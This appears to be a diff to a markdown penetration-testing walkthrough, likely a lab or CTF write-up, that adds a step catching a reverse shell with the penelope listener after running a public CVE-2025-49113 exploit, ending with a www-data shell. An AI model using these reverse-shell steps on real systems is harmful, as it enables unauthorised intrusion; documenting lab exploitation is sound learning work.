@@ -147,7 +147,26 @@ https://github.com/hakaioffsec/CVE-2025-49113-exploit
 [*] Exploiting...
 ```
 
-Ill run a reverse sh
+Ill run a reverse shell
+
+```python
+❯❯❯ penelope -p 443 
+[+] Listening for reverse shells on 0.0.0.0:443 -> 127.0.0.1 • 192.168.86.128 • 10.200.148.120
+➤  🏠 Main Menu (m) 💀 Payloads (p) 🔄 Clear (Ctrl-L) 🚫 Quit (q/Ctrl-C)
+[+] [New Reverse Shell] => kali 10.0.27.236 Linux-x86_64 👤 www-data(33) 😍️ Session ID <1>
+[+] Upgrading shell to PTY...
+[+] PTY upgrade successful via /usr/bin/python3
+[+] Interacting with session [1] • PTY • Menu key F12 ⇐
+[+] Session log: /home/kali/.penelope/sessions/kali~10.0.27.236-Linux-x86_64/2026_12_22-00_47_00-930.log
+──────────────────────────────────────────────────────────────────────────────────────────────────────────────
+www-data@kali:/$ whoami
+www-data
+www-data@kali:/$ 
+```
+
+I now have a shell
+
+
 
 
 
